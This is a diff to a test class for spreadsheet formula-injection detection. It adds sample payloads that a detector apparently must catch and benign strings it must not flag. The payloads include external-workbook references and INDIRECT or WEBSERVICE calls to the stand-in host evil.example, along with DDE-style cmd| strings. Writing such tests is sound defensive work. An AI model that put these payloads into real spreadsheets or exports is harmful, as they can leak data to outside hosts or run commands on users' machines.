@@ -86,6 +86,18 @@ class TestFormulaInjection:
             # A quote inside a sheet name is not a string quote.
             '-1-\'a"b\'!A1&"|"&WEBSERVICE("http://evil.example")',
             "-1-'a\"b'!A1+cmd|' \"'!A0",
+            # An apostrophe in a sheet name is written twice.
+            "-1-'\"a''b'!A1+cmd|' \"'!A0",
+            # A reference to another workbook is fetched without any call.
+            "+0+'\\\\evil.example\\share\\[b.xlsx]S'!A1",
+            "| -1+'\\\\evil.example\\s\\[x.xlsx]Q'!A1 |",
+            "+0+'\\\\evil.example\\s\\it''s.xlsx'!Total",
+            "+0+'http://evil.example/[b.xlsx]S'!A1",
+            "+0+'http://evil.example/b.ods'#$Sheet1.A1",
+            "+0+[b.xlsx]Sheet1!$A$1",
+            # A range operator is not one of the arithmetic operators.
+            '+A1:INDIRECT("http://evil.example")',
+            '+A1 INDIRECT("http://evil.example")',
             # A space before the bracket of a function that reaches outside.
             '+HYPERLINK ("http://evil.example","x")',
             '| -webservice  ("http://evil.example") |',
@@ -115,6 +127,9 @@ class TestFormulaInjection:
             "| -foo | a != b |",
             "@alice please check parse_args() before merging",
             "@alice foo (bar)",
+            "@alice it's in 'src/redact' [docs](a/b) now!",
+            "| -5ms | '\\\\host\\share\\b.xlsx'!A1 |",
+            "+1 'a'!",
             "| -count (old) | +sum (all) |",
             "| -5ms | HYPERLINK (docs) |",
             "@alice the HYPERLINK (docs) are stale",
